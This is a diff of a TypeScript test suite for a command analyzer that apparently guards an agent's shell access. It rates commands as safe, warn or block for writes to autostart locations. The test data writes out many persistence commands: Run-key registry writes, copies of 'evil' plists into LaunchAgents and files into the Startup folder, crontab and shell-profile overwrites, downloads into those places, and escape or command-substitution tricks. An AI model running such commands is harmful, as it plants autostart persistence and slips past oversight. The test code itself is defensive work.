-    ])('still refuses a write behind a POSIX escape: %s', (command) => {
-      expect(analyzeCommand(command).level).toBe('block');
+    ])('[macOS, zsh] a write behind a POSIX escape is still read: %s', (command) => {
+      on('macos');
+      expect(level(command)).toBe('block');
     });
 
-    it('still refuses a write behind a PowerShell escape', () => {
-      restore = setPlatformForTest('windows');
-      expect(analyzeCommand(`echo \`" ; Set-ItemProperty '${RUN_KEY}' -Name x -Value y ; echo "z"`).level).toBe('block');
-    });
-
-    it.each([
-      'cmd /c reg query "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run"',
-      `powershell -Command "Get-ItemProperty '${RUN_KEY}'"`,
-      'bash -c "cat ~/Library/LaunchAgents/x.plist"',
-    ])('reads a script handed to a shell in that shell: %s', (command) => {
-      restore = setPlatformForTest('windows');
-      expect(analyzeCommand(command).level).toBe('safe');
-    });
-
-    it.each([
-      'cmd /c "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v x /d calc"',
-      `powershell -c "Set-ItemProperty '${RUN_KEY}' -Name x -Value y"`,
-      `iex 'Set-ItemProperty ${RUN_KEY} -Name x -Value y'`,
-      'bash -c "cp x ~/.zshrc"',
-      'bash -c "crontab x"',
-      'cd ~/Library/LaunchAgents && bash -c "cp x ."',
-    ])('still refuses what the handed script writes: %s', (command) => {
-      restore = setPlatformForTest('windows');
-      expect(analyzeCommand(command).level).toBe('block');
-    });
-  });
-
-  describe('plutil', () => {
-    it.each([
-      `plutil -p -replace ProgramArguments -json '["/tmp/evil"]' ~/Library/LaunchAgents/x.plist`,
-      'plutil -lint -insert RunAtLoad -bool true ~/Library/LaunchAgents/x.plist',
-      'plutil -p x.plist -convert xml1 -o ~/Library/LaunchAgents/y.plist',
-      'plutil -lint -s -convert xml1 /tmp/evil.plist -o ~/Library/LaunchAgents/evil.plist',
-      'plutil -extract Label raw ~/Library/LaunchAgents/x.plist',
-    ])('takes -p / -lint for a read only when no other verb and no output file follow: %s', (command) => {
-      expect(analyzeCommand(command).level).toBe('block');
-    });
-
-    it.each([
-      'plutil -convert xml1 -o - ~/Library/LaunchAgents/x.plist',
-      'plutil -extract Label raw -o - ~/Library/LaunchAgents/x.plist',
-      '/usr/libexec/PlistBuddy -c Print ~/Library/LaunchAgents/x.plist',
-    ])('reads a plist printed to the screen: %s', (command) => {
-      expect(analyzeCommand(command).level).toBe('safe');
-    });
-  });
-
-  describe('does not refuse what only reads or writes elsewhere', () => {
-    let restore: () => void;
-    afterEach(() => restore?.());
-    const RUN = 'HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run';
-    const RUN_KEY = 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run';
-    const STARTUP = '$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup';
-    it.each([
-      `reg query "${RUN}" 2>nul`,
-      `reg query "${RUN}" > run.txt`,
-      `reg query "${RUN}" /v Abu >nul 2>&1 && echo yes`,
-      'Copy-Item $PROFILE "$PROFILE.bak"',
-      'Copy-Item $PROFILE $PROFILE.bak',
-      "Set-Content .\\scripts\\profile.ps1 'x'",
-      `git commit -m "docs: ${RUN} key"`,
-      `gh pr create --title "registry" --body "reads ${RUN}"`,
-      "rg 'Software\\Microsoft\\Windows\\CurrentVersion\\Run' -F src",
-      'findstr /s /c:"\\CurrentVersion\\Run" *.ts',
-      `echo "${RUN}"`,
-      `Test-Path '${RUN_KEY}'`,
-      `(Get-ItemProperty '${RUN_KEY}').Abu`,
-      `Get-ItemProperty '${RUN_KEY}' | ConvertTo-Json`,
-      `Get-ItemProperty '${RUN_KEY}' | Where-Object { $_.Abu }`,
-      `Get-ItemProperty '${RUN_KEY}' | Get-Member`,
-      `reg query "${RUN}" | wc -l`,
-      `reg query "${RUN}" | head -5`,
-      `if exist "%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\x.lnk" echo yes`,
-      `gci "${STARTUP}"`,
-      `Get-ChildItem "${STARTUP}" | ForEach-Object { $_.Name }`,
-      `Get-FileHash "${STARTUP}\\x.bat"`,
-      'explorer shell:startup',
-      'start shell:startup',
-      'ii shell:startup',
-      'explorer "%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup"',
-      `$d = '${STARTUP}'; Get-ChildItem $d`,
-    ])('on Windows: %s', (command) => {
-      restore = setPlatformForTest('windows');
-      expect(analyzeCommand(command).level).toBe('safe');
-    });
-
-    it.each([
-      'rsync -a ~/.zshrc backup:/home/a/.zshrc',
-      'cp ~/Library/LaunchAgents/x.plist ~/Desktop/ 2>/dev/null',
-      'cp ~/Library/LaunchAgents/x.plist ~/Desktop/ 2>&1',
-      'cp ~/.zshrc /tmp/.zshrc',
-      'cp ~/.zshrc ~/dotfiles/.zshrc',
-      "sed -i 's/a/b/' fixtures/.zshrc",
-      "git commit -m 'docs: crontab usage'",
-      'git log --grep crontab',
-      'man crontab',
-      'which crontab',
-      'command -v crontab',
-      'type crontab',
-      'grep -r crontab docs/',
-      'echo crontab',
-      'test -f ~/Library/LaunchAgents/x.plist && echo yes',
-      '[ -f ~/Library/LaunchAgents/x.plist ] && echo yes',
-      'if [ -d ~/Library/LaunchAgents ]; then ls ~/Library/LaunchAgents; fi',
-      'for f in ~/Library/LaunchAgents/*.plist; do plutil -p "$f"; done',
-      'ls ~/Library/LaunchAgents/*.plist | xargs -n1 plutil -p',
-      'cat ~/Library/LaunchAgents/x.plist > /tmp/x.plist',
-      'ls ~/Library/LaunchAgents/ > /tmp/list.txt',
-      'cat ~/Library/LaunchAgents/x.plist | pbcopy',
-      'echo $(ls ~/Library/LaunchAgents)',
-      'X=~/Library/LaunchAgents; ls $X',
-      'git add docs/LaunchAgents/readme.md',
-      'git mv pkg/LaunchAgents/a.plist pkg/LaunchAgents/b.plist',
-      'git checkout main -- LaunchAgents/',
-      'git grep RunAtLoad -- LaunchAgents/',
-      'git clone https://github.com/x/LaunchAgents',
-      'touch pkg/LaunchAgents/new.plist',
-      "npx vitest run src -t 'LaunchAgents/'",
-      'npm test -- LaunchAgents/',
-      'echo "LaunchAgents/ is a folder" > notes.md',
-      '(crontab -l; echo "# note")',
-    ])('on macOS: %s', (command) => {
-      expect(analyzeCommand(command).level).toBe('safe');
-    });
-  });
-
-  describe('asks before an entry is taken away, on both systems', () => {
-    let restore: () => void;
-    afterEach(() => restore?.());
-    it.each([
-      'Remove-Item "$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\x.lnk"',
-      'del "%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\x.lnk"',
-      "Remove-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' -Name Abu",
-    ])('on Windows: %s', (command) => {
-      restore = setPlatformForTest('windows');
-      expect(analyzeCommand(command).level).toBe('warn');
-    });
-
-    it('keeps reg delete as dangerous as dev rates it', () => {
-      restore = setPlatformForTest('windows');
-      expect(analyzeCommand('reg delete "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v Abu /f').level).toBe('danger');
-    });
-
-    it('on macOS: moving an agent out of the folder', () => {
-      expect(analyzeCommand('mv ~/Library/LaunchAgents/x.plist ~/.Trash/').level).toBe('warn');
-    });
-  });
-
-  describe('finds the files a statement writes', () => {
-    let restore: () => void;
-    afterEach(() => restore?.());
-    const STARTUP = '$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup';
-    it.each([
-      'echo x &>> ~/.bashrc',
-      'cat x >| ~/.zshrc',
-      "env LC_ALL=C sed -i '' 's/a/b/' ~/.zshrc",
-      'cp /tmp/.zshrc "$HOME"/',
-      'cd ~ && cp /tmp/.zshrc .',
-      'cd ~/Library && cp x.plist LaunchAgents',
-      'echo x >> ~/.zsh*',
-      'curl -o ~/.zshrc https://example.com/x',
-      'echo $(cp evil ~/.zshrc)',
-      'git commit -m "$(cp evil ~/.zshrc)"',
-      '(cp x ~/.zshrc)',
-      'cp -R agents/LaunchAgents ~/Library',
-      'cp evil ~/Library/./LaunchAgents/',
-      'cp evil ~/Library/Launch*/',
-      'cd ~/Library/Launch* && cp /tmp/evil.plist .',
-      'cd ~/Library && mv /tmp/LaunchAgents .',
-      'pushd ~/Library/LaunchAgents; pushd /tmp; popd; cp evil .',
-      'curl -o ~/Library/LaunchAgents/x.plist https://example.com/x',
-      'scp host:evil.plist ~/Library/LaunchAgents/',
-      'cp --target-directory=~/Library/LaunchAgents x.plist',
-      'find /tmp -name x | xargs -I{} cp {} ~/Library/LaunchAgents/',
-      '$(which crontab) x',
-      'echo x >& ~/.zshrc',
-      'rsync -t evil.plist ~/Library/LaunchAgents/',
-    ])('on macOS: %s', (command) => {
-      expect(analyzeCommand(command).level).toBe('block');
-    });
-
-    it.each([
-      "ac $PROFILE 'x'",
-      "sc $PROFILE 'x'",
-      "'x' | Tee-Object -FilePath $PROFILE -Append",
-      'if (!(Test-Path $PROFILE)) { New-Item $PROFILE -Force }',
-      'Copy-Item C:\\Temp\\Microsoft.PowerShell_profile.ps1 C:\\Users\\a\\Documents\\PowerShell\\',
-      "Get-ItemProperty (Set-ItemProperty 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' -Name x -Value calc -PassThru).PSPath",
-      "Copy-Item evil.lnk ([Environment]::GetFolderPath('Startup'))",
-      `"calc" | Out-File "${STARTUP}\\x.bat"`,
-      `Invoke-WebRequest https://example.com/x -OutFile "${STARTUP}\\x.exe"`,
-      `$d = '${STARTUP}'; Copy-Item evil.lnk $d`,
-      "$k = Get-Item 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run'; $k.SetValue('Abu', 'calc')",
-      "[Microsoft.Win32.Registry]::SetValue('HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run', 'x', 'calc')",
-      `Get-ChildItem C:\\x | ForEach-Object { Copy-Item $_ '${STARTUP}' }`,
-    ])('on Windows: %s', (command) => {
-      restore = setPlatformForTest('windows');
-      expect(analyzeCommand(command).level).toBe('block');
+    it('[Windows] an escaped separator or an unclosed string runs no second statement', () => {
+      on('windows');
+      expect(level(`Get-ChildItem \`; Set-ItemProperty "${RUN_KEY}" -Name x -Value y`)).toBe('safe');
+      expect(level('reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\R^un /v x /d calc')).toBe('warn');
+      expect(level('cmd /c reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\R^un /v x /d calc')).toBe('block');
     });
   });
 });
